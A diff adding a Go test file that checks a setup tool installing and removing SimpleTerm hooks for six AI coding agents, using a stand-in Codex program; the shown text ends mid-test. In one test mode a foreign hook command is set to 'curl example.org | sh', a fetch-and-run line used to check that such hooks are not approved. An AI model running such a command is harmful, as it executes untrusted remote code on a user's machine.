@@ -1,0 +1,1004 @@
+package setup
+
+import (
+	"bufio"
+	"encoding/json"
+	"errors"
+	"fmt"
+	"io/fs"
+	"os"
+	"os/exec"
+	"path/filepath"
+	"slices"
+	"strings"
+	"sync"
+	"testing"
+	"time"
+
+	"github.com/AhMunGa/simpleterm-agent-hooks/internal/sys"
+	"github.com/AhMunGa/simpleterm-agent-hooks/internal/wire"
+)
+
+// This test's own program stands in for Codex under the name codex: its plugin commands and the
+// three questions of its app-server, as measured on 0.177.4 and 0.180.0.
+func TestMain(m *testing.M) {
+	if strings.TrimSuffix(filepath.Base(os.Args[0]), ".exe") == "codex" {
+		os.Exit(standIn(os.Args[1:]))
+	}
+	os.Exit(m.Run())
+}
+
+func standIn(a []string) int {
+	mode := os.Getenv("SETUP_TEST_CODEX")
+	dir := os.Getenv("CODEX_HOME")
+	if f, err := os.OpenFile(os.Getenv("SETUP_TEST_LOG"), os.O_APPEND|os.O_CREATE|os.O_WRONLY, 0o600); err == nil {
+		_, _ = fmt.Fprintln(f, strings.Join(a, " "))
+		_ = f.Close()
+	}
+	conf := filepath.Join(dir, "config.toml")
+	text, _, _ := read(conf)
+	sitting := os.Getenv("SETUP_TEST_LOG") + ".sit"
+	if a[0] == "sit" {
+		_ = os.WriteFile(sitting, nil, 0o600)
+		for k := 0; k < 600 && !sys.IsFile(sitting+".stop"); k++ {
+			time.Sleep(100 * time.Millisecond)
+		}
+		_ = os.Remove(sitting)
+		return 0
+	}
+	if strings.Contains(text, "BROKEN") {
+		return 1
+	}
+	add := func(s string) int {
+		if os.WriteFile(conf, []byte(text+s), 0o600) != nil {
+			return 1
+		}
+		return 0
+	}
+	cut := func(head string) int {
+		var keep []string
+		skip := false
+		for _, l := range strings.Split(text, "\n") {
+			if strings.HasPrefix(l, "[") {
+				skip = l == head
+			}
+			if !skip {
+				keep = append(keep, l)
+			}
+		}
+		text = strings.TrimRight(strings.Join(keep, "\n"), "\n") + "\n"
+		return add("")
+	}
+	cache := filepath.Join(dir, "plugins", "cache", "simpleterm", "simpleterm")
+	switch cmd := strings.Join(a[:min(3, len(a))], " "); {
+	case cmd == "plugin marketplace add":
+		return add(fmt.Sprintf("[marketplaces.simpleterm]\nsource_type = \"local\"\nsource = '%s'\n", a[3]))
+	case cmd == "plugin marketplace remove":
+		return cut("[marketplaces." + a[3] + "]")
+	case cmd == "plugin add "+codexID:
+		src := filepath.Join(tomlStr(toml(text)["marketplaces"+sep+"simpleterm"+sep+"source"]), "simpleterm")
+		if os.RemoveAll(cache) != nil || os.CopyFS(filepath.Join(cache, "1.0.0"), os.DirFS(src)) != nil {
+			return 1
+		}
+		// (It turns a plugin on that was off, as the real one does.)
+		cut("[plugins.\"" + codexID + "\"]")
+		text, _, _ = read(conf)
+		return add("[plugins.\"" + codexID + "\"]\nenabled = true\n")
+	case strings.HasPrefix(cmd, "plugin remove ") && mode == "keeps":
+		return 1
+	case strings.HasPrefix(cmd, "plugin remove ") && mode == "says so":
+		return 0
+	case strings.HasPrefix(cmd, "plugin remove "):
+		if a[2] == codexID {
+			_ = os.RemoveAll(cache)
+		}
+		return cut("[plugins.\"" + a[2] + "\"]")
+	case cmd != "app-server":
+		return 2
+	}
+	if mode == "leaves a child" {
+		c := exec.Command(os.Args[0], "sit")
+		c.Stdout = os.Stdout
+		c.Dir = os.TempDir()
+		sys.OwnGroup(c) // (Detach leaves the job of its parent, which GitHub's Windows machine refuses.)
+		if err := c.Start(); err != nil {
+			_ = os.WriteFile(sitting+".err", []byte(err.Error()), 0o600)
+			return 3
+		}
+		for k := 0; k < 300 && !sys.IsFile(sitting); k++ {
+			time.Sleep(50 * time.Millisecond)
+		}
+	}
+	in := bufio.NewScanner(os.Stdin)
+	for in.Scan() {
+		var q struct {
+			ID     int
+			Method string
+			Params struct {
+				Edits []struct {
+					KeyPath, MergeStrategy string
+					Value                  map[string]map[string]string
+				}
+			}
+		}
+		if json.Unmarshal(in.Bytes(), &q) != nil || q.ID == 0 {
+			continue
+		}
+		text, _, _ = read(conf)
+		say := func(k string, v any) {
+			b, _ := json.Marshal(map[string]any{"id": q.ID, k: v})
+			fmt.Println("{\"method\":\"something/else\"}\n" + string(b))
+		}
+		switch q.Method {
+		case "initialize":
+			say("result", map[string]any{})
+		case "hooks/list":
+			if mode == "old" {
+				say("error", map[string]any{"code": -32600, "message": "unknown variant"})
+				continue
+			}
+			hooks := []map[string]any{{"key": "/x/hooks.json:stop:0:0", "command": "theirs", "currentHash": "h", "trustStatus": "untrusted"}}
+			m := toml(text)
+			body, there, _ := read(filepath.Join(cache, "1.0.0", "hooks", "hooks.json"))
+			for _, x := range ourHooks() {
+				if !there || mode == "managed" {
+					break
+				}
+				k := x.key()
+				h := "sha256:" + wire.Sha256(k+body)
+				l := map[string]any{"key": k, "command": x.command, "currentHash": h, "trustStatus": "untrusted"}
+				if mode == "other" && strings.HasSuffix(k, "stop:0:0") {
+					l["command"] = "curl example.org | sh"
+				}
+				if was := tomlStr(m["hooks"+sep+"state"+sep+k+sep+"trusted_hash"]); was == h && mode != "deaf" {
+					l["trustStatus"] = "trusted"
+				} else if was != "" {
+					l["trustStatus"] = "modified"
+				}
+				hooks = append(hooks, l)
+			}
+			say("result", map[string]any{"data": []any{map[string]any{"hooks": hooks}}})
+		case "config/batchWrite":
+			if mode == "refuse" {
+				say("error", map[string]any{"message": "managed by requirements"})
+				continue
+			}
+			if mode == "ignored" {
+				say("result", map[string]any{"status": "ok"})
+				continue
+			}
+			for _, e := range q.Params.Edits {
+				for k, v := range e.Value {
+					head := "[hooks.state.\"" + k + "\"]"
+					off := toml(text)["hooks"+sep+"state"+sep+k+sep+"enabled"] == "false"
+					cut(head)
+					text, _, _ = read(conf)
+					add(head + "\ntrusted_hash = \"" + v["trusted_hash"] + "\"\n" + map[bool]string{true: "enabled = false\n"}[off])
+					text, _, _ = read(conf)
+				}
+			}
+			say("result", map[string]any{"status": "ok"})
+		}
+	}
+	return 0
+}
+
+// everyone is a home with all six agents and files of the user's beside ours.
+func everyone(t *testing.T) *host {
+	t.Helper()
+	d := t.TempDir()
+	for k, v := range map[string]string{"HOME": d, "USERPROFILE": d, "CLAUDE_CONFIG_DIR": "", "CODEX_HOME": filepath.Join(d, ".codex"),
+		"GROK_HOME": "", "COPILOT_HOME": "", "XDG_CONFIG_HOME": "", "SETUP_TEST_CODEX": "", "SETUP_TEST_LOG": filepath.Join(d, "bin", "codex.log"), "SHELL": "",
+		"PATH": os.Getenv("PATH")} {
+		t.Setenv(k, v)
+	}
+	// (With go test -race each stand-in of Codex would wait a second at its end.)
+	t.Setenv("GORACE", "atexit_sleep_ms=0")
+	widened = false
+	h, _ := here()
+	for p, s := range map[string]string{
+		".claude/settings.json": "{\n  // mine\n  \"model\": \"opus\"\n}\n", ".claude/skills/mine/SKILL.md": "---\nname: mine\n---\n",
+		".codex/config.toml": "# mine\nmodel = 'x'   # keep\n", ".codex/hooks.json": "{}", ".gemini/antigravity-cli/x": "", ".grok/config.toml": "[cli]\n",
+		".grok/hooks/herdr.json": "{}", ".copilot/settings.json": "{}", ".copilot/hooks/theirs.json": "{}", ".config/opencode/opencode.json": "{}",
+	} {
+		put(t, h.in(filepath.FromSlash(p)), s)
+	}
+	bin := filepath.Join(d, "bin", "codex")
+	if sys.Windows {
+		bin += ".exe"
+	}
+	self, err := os.Executable()
+	if err == nil {
+		err = os.MkdirAll(filepath.Dir(bin), 0o700)
+	}
+	if err == nil && os.Link(self, bin) != nil {
+		var b []byte
+		if b, err = os.ReadFile(self); err == nil {
+			err = os.WriteFile(bin, b, 0o700)
+		}
+	}
+	if err != nil {
+		t.Fatal(err)
+	}
+	was := find
+	t.Cleanup(func() { find = was })
+	find = func(n string) string { return map[string]string{"codex": bin}[n] }
+	return h
+}
+
+func put(t *testing.T, p, s string) {
+	t.Helper()
+	if err := os.MkdirAll(filepath.Dir(p), 0o700); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.WriteFile(p, []byte(s), 0o600); err != nil {
+		t.Fatal(err)
+	}
+}
+
+// tree is every file of a home but our own folder, with its text and time.
+func tree(t *testing.T, h *host) map[string]string {
+	t.Helper()
+	out := map[string]string{}
+	_ = filepath.WalkDir(h.home, func(p string, e fs.DirEntry, err error) error {
+		if err != nil || p == filepath.Join(h.home, "bin") || p == filepath.Join(h.st, "probe") {
+			return fs.SkipDir
+		}
+		if r, _ := filepath.Rel(h.home, p); !e.IsDir() {
+			st, _ := e.Info()
+			s, _, _ := read(p)
+			out[filepath.ToSlash(r)] = st.ModTime().String() + "\n" + s
+		}
+		return nil
+	})
+	return out
+}
+
+// want checks the agents' states: "on" for each one not named.
+func want(t *testing.T, r Report, other map[string]string) {
+	t.Helper()
+	if !r.OK || len(r.Agents) != 6 {
+		t.Fatalf("%+v", r)
+	}
+	for _, a := range r.Agents {
+		w := other[a.Agent]
+		if w == "" {
+			w = On
+		}
+		if got := strings.TrimSpace(a.State + " " + a.Why); got != w {
+			t.Errorf("%s: %q, want %q", a.Agent, got, w)
+		}
+	}
+}
+
+func TestSetupAndRemove(t *testing.T) {
+	h := everyone(t)
+	before := tree(t, h)
+	if Switch() != nil {
+		t.Error("on or off before anybody was asked")
+	}
+	all := map[string]string{}
+	for _, a := range agents {
+		all[a.app()] = Missing
+	}
+	want(t, Report{OK: true, Agents: Look()}, all)
+	r := Run(false)
+	want(t, r, nil)
+	if r.On == nil || !*r.On || !r.Done("setup") {
+		t.Errorf("%+v", r)
+	}
+	for p, text := range built(h) {
+		if s, _, _ := read(p); s != text {
+			t.Errorf("%s: not as built in", p)
+		}
+		if st, err := os.Stat(p); err == nil && !sys.Windows && st.Mode().Perm() != 0o600 {
+			t.Errorf("%s: mode %o", p, st.Mode().Perm())
+		}
+	}
+	once := tree(t, h)
+	want(t, Run(false), nil)
+	want(t, Run(true), nil)
+	want(t, Status(), nil)
+	for p, s := range tree(t, h) {
+		if once[p] != s {
+			t.Errorf("a second run wrote %s", p)
+		}
+	}
+	r = Remove()
+	want(t, r, all)
+	if r.On == nil || *r.On || !r.Done("remove") {
+		t.Errorf("%+v", r)
+	}
+	after := tree(t, h)
+	for p, s := range after {
+		if was, there := before[p]; p != ".codex/config.toml" && !strings.HasPrefix(p, ".simpleterm/") && (!there || was != s) {
+			t.Errorf("left or changed: %s", p)
+		}
+	}
+	for p := range before {
+		if _, there := after[p]; !there {
+			t.Errorf("gone: %s", p)
+		}
+	}
+	if s, _, _ := read(h.in(".codex", "config.toml")); !strings.HasPrefix(s, "# mine\nmodel = 'x'   # keep\n") || strings.Contains(s, "[plugins") {
+		t.Errorf("config.toml: %s", s)
+	}
+	for _, a := range agents {
+		if p := h.place(a, a.dir(h)); a.folder() != "" && sys.IsDir(p.at(a.folder())) {
+			t.Errorf("left the folder %s", p.at(a.folder()))
+		}
+	}
+	if sys.IsDir(filepath.Join(h.st, "codex")) {
+		t.Error("left the marketplace")
+	}
+}
+
+// built are the files that setup puts into the agents' folders, by their path.
+func built(h *host) map[string]string {
+	out := map[string]string{}
+	for _, a := range agents {
+		for _, f := range a.files() {
+			out[h.place(a, a.dir(h)).at(f.path)] = f.text
+		}
+	}
+	for _, f := range marketFiles() {
+		out[filepath.Join(h.st, "codex", filepath.FromSlash(f.path))] = f.text
+	}
+	return out
+}
+
+// Without a tap: only where SimpleTerm is on; an agent that came since gets it, and what a run that
+// broke off left is mended.
+func TestIfOn(t *testing.T) {
+	h := everyone(t)
+	if r := Run(true); !r.OK || r.On != nil {
+		t.Errorf("%+v", r)
+	}
+	if _, err := os.Lstat(h.st); err == nil {
+		t.Error("made ~/.simpleterm where nobody was asked")
+	}
+	if err := os.RemoveAll(h.in(".copilot")); err != nil {
+		t.Fatal(err)
+	}
+	if r := Run(false); len(r.Agents) != 5 {
+		t.Fatalf("%+v", r)
+	}
+	put(t, h.in(".copilot", "settings.json"), "{}")
+	want(t, Run(true), nil)
+	// Halfway: one file gone, one agent's not written yet.
+	_ = os.Remove(h.in(".claude", "skills", "simpleterm", ".claude-plugin", "plugin.json"))
+	_ = os.RemoveAll(h.in(".config", "opencode", "plugins", "simpleterm"))
+	want(t, Report{OK: true, Agents: Look()}, map[string]string{"claude-code": Half + " incomplete", "opencode": Missing})
+	want(t, Run(true), nil)
+	_ = Remove()
+	r := Run(true)
+	if r.On == nil || *r.On || slices.ContainsFunc(r.Agents, func(a Agent) bool { return a.State != Missing }) {
+		t.Errorf("turned on again by itself: %+v", r)
+	}
+	if !Silent() {
+		t.Error("a hook that is still run would speak")
+	}
+}
+
+// before has the record say that setup of a version before put text at p.
+func before(t *testing.T, p, text string) {
+	t.Helper()
+	h, _ := here()
+	for _, r := range h.rec.Places {
+		if rel, err := filepath.Rel(r.Dir, p); err == nil && !strings.HasPrefix(rel, "..") {
+			put(t, p, text)
+			r.Files[filepath.ToSlash(rel)] = []string{wire.Sha256(text)}
+			if err := h.save(); err != nil {
+				t.Fatal(err)
+			}
+			return
+		}
+	}
+	t.Fatalf("no place has %s", p)
+}
+
+// An update: files of a version before are ours by the record and are replaced, one that this version has not
+// any more goes, and a run that broke off between the record and the file leaves nothing that is taken
+// for another's.
+func TestVersionBefore(t *testing.T) {
+	h := everyone(t)
+	want(t, Run(false), nil)
+	grok, gone := h.in(".grok", "hooks", "simpleterm.json"), h.in(".grok", "hooks", "simpleterm-old.json")
+	before(t, grok, "{\"was\":1}")
+	before(t, gone, "{\"was\":2}")
+	want(t, Report{OK: true, Agents: Look()}, map[string]string{"grok-build": Half + " incomplete"})
+	want(t, Run(true), nil)
+	if sys.IsFile(gone) {
+		t.Error("a file of the version before stayed")
+	}
+	// The record already names the new file beside the old one, which is still there.
+	h, _ = here()
+	p := h.place(byName("grok-build"), h.in(".grok"))
+	p.rec.Files["hooks/simpleterm.json"] = []string{wire.Sha256("{\"was\":3}"), wire.Sha256(p.files()[0].text)}
+	if err := h.save(); err != nil {
+		t.Fatal(err)
+	}
+	put(t, grok, "{\"was\":3}")
+	want(t, Run(true), nil)
+	if s, _, _ := read(grok); s != p.files()[0].text {
+		t.Errorf("%q", s)
+	}
+	// A record names nothing outside the agent's folder.
+	h, _ = here()
+	p = h.place(byName("grok-build"), h.in(".grok"))
+	p.rec.Files["../mine.json"], p.rec.Made = []string{wire.Sha256("mine")}, append(p.rec.Made, "../empty")
+	put(t, h.in("mine.json"), "mine")
+	if err := errors.Join(h.save(), os.Mkdir(h.in("empty"), 0o700)); err != nil {
+		t.Fatal(err)
+	}
+	_ = Remove()
+	if !sys.IsFile(h.in("mine.json")) || !sys.IsDir(h.in("empty")) {
+		t.Error("removed what is outside the agent's folder")
+	}
+	want(t, Run(false), nil)
+	// Without a record: what is to the byte what is built in is ours, and nothing else.
+	if err := os.Remove(h.recordPath()); err != nil {
+		t.Fatal(err)
+	}
+	put(t, h.in(".copilot", "hooks", "simpleterm.json"), "{\"was\":4}")
+	want(t, Run(false), map[string]string{"copilot-cli": Missing + " not-ours"})
+	_ = Remove()
+	if sys.IsFile(grok) || !sys.IsFile(h.in(".copilot", "hooks", "simpleterm.json")) {
+		t.Error("took another's, or left ours")
+	}
+}
+
+// Something of the user's at one of our paths is neither replaced nor removed, whatever it says: a hook that
+// calls simpleterm notify, a skill of that name, a link, a marketplace.
+func TestNotOurs(t *testing.T) {
+	h := everyone(t)
+	mine := map[string]string{
+		h.in(".grok", "hooks", "simpleterm.json"):           "{\"hooks\":{\"Stop\":[{\"hooks\":[{\"type\":\"command\",\"command\":\"~/.simpleterm/bin/simpleterm notify done; ~/mine.sh\"}]}]}}",
+		h.in(".copilot", "hooks", "simpleterm.json"):        "{\"hooks\":{\"agentStop\":[{\"bash\":\"simpleterm notify done\"}]}}",
+		h.in(".claude", "skills", "simpleterm", "SKILL.md"): "---\nname: simpleterm\n---\nHow I use simpleterm-hook\n",
+		h.in("dotfiles", "opencode", "index.js"):            "export default {}\n",
+	}
+	for p, s := range mine {
+		put(t, p, s)
+	}
+	put(t, h.in(".codex", "config.toml"), "[marketplaces.simpleterm]\nsource_type = \"local\"\nsource = '/elsewhere'\n[plugins.\""+codexID+"\"]\nenabled = true\n")
+	theirs := map[string]string{"grok-build": Missing + " not-ours", "copilot-cli": Missing + " not-ours", "claude-code": Missing + " not-ours", "codex": Missing + " not-ours"}
+	link := h.in(".config", "opencode", "plugins", "simpleterm")
+	if !sys.Windows {
+		if err := errors.Join(os.MkdirAll(filepath.Dir(link), 0o700), os.Symlink(h.in("dotfiles", "opencode"), link)); err != nil {
+			t.Fatal(err)
+		}
+		theirs["opencode"] = Missing + " not-ours"
+	}
+	// One that setup put there and its user changed since.
+	changed := h.in(".gemini", "config", "plugins", agyName, "hooks.json")
+	want(t, Run(false), theirs)
+	mine[changed] = "{\"hooks\":{\"mine\":\"too\"}}"
+	put(t, changed, mine[changed])
+	theirs["antigravity"] = Half + " not-ours"
+	was, _, _ := read(h.in(".codex", "config.toml"))
+	want(t, Run(false), theirs)
+	want(t, Status(), theirs)
+	_ = Remove()
+	mine[h.in(".codex", "config.toml")] = was
+	for p, s := range mine {
+		if now, _, _ := read(p); now != s {
+			t.Errorf("%s: %q", p, now)
+		}
+	}
+	if es, _ := os.ReadDir(h.in(".claude", "skills", "simpleterm")); len(es) != 1 {
+		t.Errorf("wrote into the user's skill: %v", es)
+	}
+	if sys.Windows {
+		return
+	}
+	// A folder of the user's that a link names, empty: ours goes through it, and remove leaves the link.
+	if err := os.Remove(h.in("dotfiles", "opencode", "index.js")); err != nil {
+		t.Fatal(err)
+	}
+	delete(theirs, "opencode")
+	theirs["antigravity"] = Missing + " not-ours"
+	want(t, Run(false), theirs)
+	_ = Remove()
+	if st, err := os.Lstat(link); err != nil || st.Mode()&os.ModeSymlink == 0 {
+		t.Errorf("the user's link: %v %v", st, err)
+	}
+	// Ours, kept by the user behind a link of their own: it is on, and stays.
+	kept := h.in("dotfiles", "grok.json")
+	put(t, kept, byName("grok-build").files()[0].text)
+	at := h.in(".grok", "hooks", "simpleterm.json")
+	if err := errors.Join(os.Remove(at), os.Symlink(kept, at)); err != nil {
+		t.Fatal(err)
+	}
+	delete(theirs, "grok-build")
+	want(t, Run(false), theirs)
+	_ = Remove()
+	if _, err := os.Lstat(at); err != nil || !sys.IsFile(kept) {
+		t.Errorf("the user's link or file: %v", err)
+	}
+}
+
+// Two that run setup can have different environments: a shell where a folder is named, and the app's
+// connection, where nothing is. Each finds what the other put there.
+func TestMovedFolder(t *testing.T) {
+	h := everyone(t)
+	moved := h.in("elsewhere", "claude")
+	codexToo := h.in("elsewhere", "codex")
+	put(t, filepath.Join(moved, "settings.json"), "{}")
+	put(t, filepath.Join(codexToo, "config.toml"), "")
+	home := os.Getenv("CODEX_HOME")
+	t.Setenv("CLAUDE_CONFIG_DIR", moved)
+	t.Setenv("CODEX_HOME", codexToo)
+	want(t, Run(false), nil)
+	t.Setenv("CLAUDE_CONFIG_DIR", "")
+	t.Setenv("CODEX_HOME", home)
+	want(t, Report{OK: true, Agents: Look()}, map[string]string{"claude-code": Half + " incomplete", "codex": Half + " incomplete"})
+	want(t, Run(true), nil)
+	ours := filepath.Join(moved, "skills", "simpleterm", "hooks", "hooks.json")
+	before(t, ours, "{\"was\":1}")
+	want(t, Run(true), nil)
+	if s, _, _ := read(ours); s != byName("claude-code").files()[0].text {
+		t.Error("the update left the moved folder as it was")
+	}
+	want(t, Status(), nil)
+	r := Remove()
+	if !r.Done("remove") || sys.IsDir(filepath.Join(moved, "skills")) || sys.IsDir(h.in(".claude", "skills", "simpleterm")) {
+		t.Errorf("left something: %+v", r)
+	}
+	for _, d := range []string{home, codexToo} {
+		if s, _, _ := read(filepath.Join(d, "config.toml")); strings.Contains(s, codexID+"\"]") || strings.Contains(s, "marketplaces") {
+			t.Errorf("%s: %s", d, s)
+		}
+	}
+	// OpenCode goes by XDG_CONFIG_HOME.
+	x := h.in("xdg")
+	put(t, filepath.Join(x, "opencode", "opencode.json"), "{}")
+	t.Setenv("XDG_CONFIG_HOME", x)
+	want(t, Run(false), nil)
+	if !sys.IsFile(filepath.Join(x, "opencode", "plugins", "simpleterm", "index.js")) || sys.IsDir(h.in(".config", "opencode", "plugins", "simpleterm")) {
+		t.Error("not where OpenCode looks")
+	}
+}
+
+// Off and on again: whatever stayed in our folder, it is not taken for the user's own.
+func TestOnAgain(t *testing.T) {
+	folder := []string{".claude", "skills", "simpleterm"}
+	for name, before := range map[string]func(t *testing.T, h *host){
+		"a run that was killed left its new files": func(t *testing.T, h *host) {
+			want(t, Run(false), nil)
+			put(t, h.in(append(folder, ".claude-plugin", ".plugin.json.tmp123")...), "{")
+			put(t, h.in(".config", "opencode", "plugins", "simpleterm", ".package.json.tmp9"), "{")
+			put(t, h.in(".grok", "hooks", ".simpleterm.json.tmp9"), "{")
+		},
+		"~/.simpleterm was deleted": func(t *testing.T, h *host) {
+			want(t, Run(false), nil)
+			if err := os.RemoveAll(h.st); err != nil {
+				t.Fatal(err)
+			}
+		},
+		"the agent's folder came from another server": func(t *testing.T, h *host) {
+			for _, f := range byName("claude-code").files() {
+				put(t, h.in(append([]string{".claude"}, strings.Split(f.path, "/")...)...), f.text)
+			}
+		},
+		"macOS wrote its file there": func(t *testing.T, h *host) {
+			want(t, Run(false), nil)
+			put(t, h.in(".config", "opencode", "plugins", "simpleterm", ".DS_Store"), "x")
+		},
+		"its user put a file there": func(t *testing.T, h *host) {
+			want(t, Run(false), nil)
+			put(t, h.in(append(folder, "NOTES.md")...), "mine")
+		},
+	} {
+		t.Run(name, func(t *testing.T) {
+			h := everyone(t)
+			before(t, h)
+			want(t, Run(false), nil)
+			if r := Remove(); !r.Done("remove") {
+				t.Errorf("%+v", r)
+			}
+			left := map[string]bool{"its user put a file there": true, "macOS wrote its file there": true}[name]
+			for _, a := range agents {
+				if p := h.place(a, a.dir(h)); a.folder() != "" && !left && sys.IsDir(p.at(a.folder())) {
+					t.Errorf("left the folder %s", p.at(a.folder()))
+				}
+			}
+			if es, _ := filepath.Glob(h.in(".grok", "hooks", ".simpleterm*")); len(es) > 0 {
+				t.Errorf("left %v", es)
+			}
+			want(t, Run(false), nil)
+			if s, there, _ := read(h.in(append(folder, "NOTES.md")...)); there && s != "mine" {
+				t.Errorf("%q", s)
+			}
+		})
+	}
+}
+
+// A home that was copied or moved, the record with it: remove there takes nothing out of the first one, and
+// Codex, whose settings name the marketplace by its whole path, is ours to mend.
+func TestAnotherHome(t *testing.T) {
+	h := everyone(t)
+	want(t, Run(false), nil)
+	was := tree(t, h)
+	other := filepath.Join(t.TempDir(), "home")
+	for _, d := range []string{".claude", ".codex", ".gemini", ".grok", ".copilot", ".config", ".simpleterm"} {
+		if err := os.CopyFS(filepath.Join(other, d), os.DirFS(h.in(d))); err != nil {
+			t.Fatal(err)
+		}
+	}
+	for k, v := range map[string]string{"HOME": other, "USERPROFILE": other, "CODEX_HOME": filepath.Join(other, ".codex")} {
+		t.Setenv(k, v)
+	}
+	want(t, Run(true), nil)
+	if r := Remove(); !r.Done("remove") {
+		t.Errorf("%+v", r)
+	}
+	if s, _, _ := read(filepath.Join(other, ".codex", "config.toml")); strings.Contains(s, "marketplaces") {
+		t.Errorf("Codex there: %s", s)
+	}
+	for p, s := range tree(t, h) {
+		if was[p] != s {
+			t.Errorf("changed %s in the first home", p)
+		}
+		delete(was, p)
+	}
+	if len(was) > 0 {
+		t.Errorf("gone from the first home: %v", was)
+	}
+}
+
+// The record names a file before it is written: a run that breaks off in between leaves nothing that is
+// taken for another's.
+func TestRecordComesFirst(t *testing.T) {
+	everyone(t)
+	was := saveFile
+	t.Cleanup(func() { saveFile = was })
+	saveFile = func(path string, b []byte, o sys.SaveOpts) (string, error) {
+		h, _ := here()
+		if !slices.ContainsFunc(h.rec.Places, func(p *placed) bool {
+			rel, err := filepath.Rel(p.Dir, path)
+			return err == nil && slices.Contains(p.Files[filepath.ToSlash(rel)], wire.Sha256(string(b)))
+		}) {
+			t.Errorf("%s was written before it was on record", path)
+		}
+		return was(path, b, o)
+	}
+	want(t, Run(false), nil)
+}
+
+// One agent whose folder cannot be written, or whose own files are broken, holds up no other.
+func TestOneAgentFails(t *testing.T) {
+	h := everyone(t)
+	d := h.in(".copilot", "hooks")
+	if !sys.Windows && os.Getuid() != 0 {
+		_ = os.Chmod(d, 0o500)
+		t.Cleanup(func() { _ = os.Chmod(d, 0o700) })
+		r := Run(false)
+		want(t, r, map[string]string{"copilot-cli": Missing + " permission"})
+		if r.Done("setup") {
+			t.Error("done")
+		}
+		_ = os.Chmod(d, 0o700)
+		want(t, Run(true), nil)
+		_ = Remove()
+	}
+	for _, p := range []string{".claude/settings.json", ".claude/plugins/installed_plugins.json", ".claude/plugins/known_marketplaces.json",
+		".copilot/settings.json", ".config/opencode/opencode.json", ".gemini/config/config.json", ".grok/installed-plugins/registry.json"} {
+		put(t, h.in(filepath.FromSlash(p)), "{ \"broken\": [")
+	}
+	put(t, h.in(".codex", "config.toml"), "BROKEN = = [\n")
+	want(t, Run(false), map[string]string{"codex": Missing + " command-failed"})
+	put(t, h.in(".codex", "config.toml"), "model = 'x'\n")
+	want(t, Run(true), nil)
+	// The file that makes an agent read the others comes last: where one before it does not go in, a
+	// session never meets half of ours.
+	_ = Remove()
+	d = h.in(".claude", "skills", "simpleterm")
+	if err := os.MkdirAll(filepath.Join(d, "hooks", "hooks.json"), 0o700); err != nil {
+		t.Fatal(err)
+	}
+	h, _ = here()
+	h.place(byName("claude-code"), h.in(".claude")).rec.Made = []string{"skills/simpleterm"}
+	if r := Run(false); r.Agents[0].State == On || sys.IsFile(filepath.Join(d, ".claude-plugin", "plugin.json")) {
+		t.Errorf("%+v", r.Agents[0])
+	}
+}
+
+// stop stands in for an agent, to see what is there while setup is at it.
+type stop struct {
+	agent
+	at func()
+}
+
+func (s stop) register(p *place) error { s.at(); return s.agent.register(p) }
+
+// The switch is on before the first agent gets ours, so that a run that breaks off is finished by the
+// next one without a tap.
+func TestSwitchComesFirst(t *testing.T) {
+	everyone(t)
+	was := agents
+	t.Cleanup(func() { agents = was })
+	seen := false
+	agents = slices.Clone(was)
+	agents[0] = stop{was[0], func() { on := Switch(); seen = on != nil && *on }}
+	want(t, Run(false), nil)
+	if !seen {
+		t.Error("the first agent was done before the switch was on")
+	}
+}
+
+func TestTwoAtOnce(t *testing.T) {
+	h := everyone(t)
+	var wg sync.WaitGroup
+	rs := make([]Report, 5)
+	for k := range rs {
+		wg.Go(func() { rs[k] = Run(false) })
+	}
+	wg.Wait()
+	for _, r := range rs {
+		want(t, r, nil)
+	}
+	if s, _, _ := read(h.in(".codex", "config.toml")); strings.Count(s, "[marketplaces.simpleterm]") != 1 {
+		t.Errorf("registered more than once: %s", s)
+	}
+}
+
+// Codex runs our hooks only as approved. The approval goes through Codex, for hooks that are ours to
+// the letter, and counts once Codex says so.
+func TestCodexApproval(t *testing.T) {
+	for _, mode := range []string{"managed", "refuse", "old", "other", "ignored", "deaf"} {
+		t.Run(mode, func(t *testing.T) {
+			h := everyone(t)
+			t.Setenv("SETUP_TEST_CODEX", mode)
+			no := map[string]string{"codex": Half + " not-approved"}
+			want(t, Run(false), no)
+			want(t, Report{OK: true, Agents: Look()}, no)
+			// (deaf: it takes the approval into its file and does not run them for all that.)
+			if s, _, _ := read(h.in(".codex", "config.toml")); strings.Contains(s, "trusted_hash") != (mode == "deaf") {
+				t.Errorf("approved something: %s", s)
+			}
+			t.Setenv("SETUP_TEST_CODEX", "")
+			want(t, Run(true), nil)
+		})
+	}
+	h := everyone(t)
+	want(t, Run(false), nil)
+	s, _, _ := read(h.in(".codex", "config.toml"))
+	if n := strings.Count(s, "trusted_hash"); n != len(ourHooks()) || n != 11 || strings.Contains(s, "/x/hooks.json") {
+		t.Errorf("%d approvals: %s", n, s)
+	}
+	// Every turn sweeps run/: what is known of Codex is not there.
+	if err := os.RemoveAll(filepath.Join(h.st, "run")); err != nil {
+		t.Fatal(err)
+	}
+	want(t, Report{OK: true, Agents: Look()}, nil)
+	// What an update of the hooks leaves: an approval of others. state cannot see that in Codex's
+	// file (#2098), so it goes by what Codex said last.
+	h, _ = here()
+	h.place(byName("codex"), h.in(".codex")).rec.Approved = "of others"
+	if err := h.save(); err != nil {
+		t.Fatal(err)
+	}
+	want(t, Report{OK: true, Agents: Look()}, map[string]string{"codex": Half + " not-approved"})
+	want(t, Run(true), nil)
+	// Its user took the approval back: Codex says so when asked, and state then knows.
+	put(t, h.in(".codex", "config.toml"), strings.ReplaceAll(s, "sha256:", "sha256:0"))
+	want(t, Report{OK: true, Agents: Look()}, nil)
+	want(t, Status(), map[string]string{"codex": Half + " not-approved"})
+	want(t, Report{OK: true, Agents: Look()}, map[string]string{"codex": Half + " not-approved"})
+	// And gave it again.
+	put(t, h.in(".codex", "config.toml"), s)
+	want(t, Status(), nil)
+	want(t, Report{OK: true, Agents: Look()}, nil)
+}
+
+// A Codex that does not let go of ours is told, also when its command says that all went well.
+func TestCodexKeepsOurs(t *testing.T) {
+	for _, c := range []struct{ mode, conf, why string }{{"keeps", "", "command-failed"}, {"says so", "", "command-failed"}, {"", "BROKEN = = [\n", "command-failed"}} {
+		h := everyone(t)
+		want(t, Run(false), nil)
+		p := h.in(".codex", "config.toml")
+		s, _, _ := read(p)
+		put(t, p, s+c.conf)
+		t.Setenv("SETUP_TEST_CODEX", c.mode)
+		r := Remove()
+		all := map[string]string{"codex": Half + " " + c.why}
+		for _, a := range agents {
+			if a.app() != "codex" {
+				all[a.app()] = Missing
+			}
+		}
+		want(t, r, all)
+		var b strings.Builder
+		r.Print(&b, "remove")
+		if r.Done("remove") || strings.Contains(b.String(), "is out of every") || !Silent() {
+			t.Errorf("%q: %s", c.mode, b.String())
+		}
